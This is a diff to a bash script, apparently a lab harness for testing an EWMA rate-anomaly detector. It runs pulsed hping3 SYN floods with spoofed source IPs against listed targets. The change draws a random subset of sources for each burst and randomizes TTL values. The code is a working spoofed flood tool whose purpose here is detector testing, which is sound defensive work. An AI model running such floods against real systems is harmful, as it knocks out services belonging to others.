@@ -4,6 +4,12 @@
 # baseline. Tests whether rate_z spikes are caught, or smoothed away by the
 # EWMA's asymmetric decay.
 #
+# One process per source per burst used to mean 120 concurrent hping3
+# processes every burst; found 2026-12-09 that this overwhelms the lab
+# attacker VM's 2 vCPUs (same root cause as low_and_slow/attack_mp). Each
+# burst now uses a fresh random subset of WORKER_COUNT sources instead of
+# the whole pool, so the pool still contributes variety across bursts.
+#
 # Usage: sudo ./pulse_flood [targets_file] [source_ips_file] [duration_s] [on_s] [off_s]
 
 set -e
@@ -12,17 +18,21 @@ SOURCES_FILE="${2:-/tmp/source_ips.txt}"
 DURATION="${3:-300}"
 ON="${4:-8}"
 OFF="${5:-20}"
+WORKER_COUNT=20
 
 mapfile -t TARGETS < "$TARGETS_FILE"
-mapfile -t SOURCES < "$SOURCES_FILE"
+mapfile -t ALL_SOURCES < "$SOURCES_FILE"
 END=$((SECONDS + DURATION))
 
 while [[ $SECONDS -lt $END ]]; do
+    mapfile -t SOURCES < <(printf '%s\n' "${ALL_SOURCES[@]}" | shuf -n "$WORKER_COUNT")
+    [[ ${#SOURCES[@]} -eq 0 ]] && SOURCES=("${ALL_SOURCES[@]}")
     PIDS=()
     i=0
     for src in "${SOURCES[@]}"; do
         target="${TARGETS[$((i % ${#TARGETS[@]}))]}"
-        timeout "$ON" hping3 -S -p "${target##*:}" -a "$src" -i u500 \
+        ttl=$(( RANDOM % 64 + 40 ))
+        timeout "$ON" hping3 -S -p "${target##*:}" -a "$src" --ttl "$ttl" -i u500 \
             "${target%%:*}" >/dev/null 2>&1 &
         PIDS+=($!)
         i=$((i + 1))
